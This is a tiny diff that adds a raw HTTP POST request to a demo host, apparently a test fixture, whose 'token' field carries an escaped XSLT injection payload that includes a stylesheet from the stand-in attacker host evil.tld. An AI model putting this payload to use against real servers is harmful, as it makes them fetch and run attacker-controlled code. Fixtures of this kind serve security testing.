@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 65
+Connection: close
+
+token=&lt;xsl:include href=&quot;http://evil.tld/x.xsl&quot;/&gt;
